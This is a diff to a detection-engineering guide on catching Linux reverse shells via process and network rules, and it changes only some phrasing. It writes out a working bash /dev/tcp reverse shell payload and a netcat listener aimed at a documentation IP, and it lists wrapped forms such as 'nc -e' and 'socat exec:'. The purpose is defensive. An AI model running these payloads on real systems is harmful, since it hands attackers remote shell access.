@@ -9,13 +9,13 @@ attack: ["T1059.004", "T1059.006"]
 > [!TIP] Do this
 > 1. Alert on a shell process opening an outbound connection. It catches every `/dev/tcp` trick whatever the syntax, and shells have almost no other reason to open sockets.
 > 2. Add a process rule for the wrapped forms (`bash -c`, `nc -e`, `python -c`, `socat exec:`) built from what every variant of each payload shares.
-> 3. Exclude container health checks that use `/dev/tcp` in a [filter file](/docs/pipelines/filters) by destination, never by command line.
+> 3. Exclude container health checks that use `/dev/tcp` in a [filter file](/docs/pipelines/filters) by destination instead of command line.
 
 ## Shell redirection leaves no process
 
-A web shell or a command injection bug gives an attacker one command at a time, so the first thing they run is a reverse shell back to a listener such as `nc -lvnp 443` on 203.0.113.10. The classic payload is `bash -i >& /dev/tcp/203.0.113.10/443 0>&1`, and `/dev/tcp` is not a file at all. Bash itself opens the socket when it sees that path in a redirection, which means no process is ever created with `/dev/tcp` in its arguments when someone types the line into an interactive shell.
+A web shell or a command injection bug gives an attacker one command at a time, so the first thing they run is a reverse shell back to a listener such as `nc -lvnp 443` on 203.0.113.10. The classic payload is `bash -i >& /dev/tcp/203.0.113.10/443 0>&1`, and `/dev/tcp` is not a file at all. Bash itself opens the socket when it sees that path in a redirection, which means bash starts no process with `/dev/tcp` in its arguments when someone types the line into an interactive shell.
 
-The process rule only sees the payload when something wraps it, which an exploit nearly always does. A web shell runs `sh -c "bash -c 'bash -i >& /dev/tcp/...'"`, a cron entry runs it through `/bin/sh -c`, and that wrapper's command line is what Sysmon for Linux, auditd `execve` and Elastic Defend record. The network rule further down catches the unwrapped case, so always deploy the two together.
+The process rule only sees the payload when something wraps it, which most exploits do. A web shell runs `sh -c "bash -c 'bash -i >& /dev/tcp/...'"`, a cron entry runs it through `/bin/sh -c`, and that wrapper's command line is what Sysmon for Linux, auditd `execve` and Elastic Defend record. The network rule further down catches the unwrapped case, so deploy the two together.
 
 ## The broken process rule
 
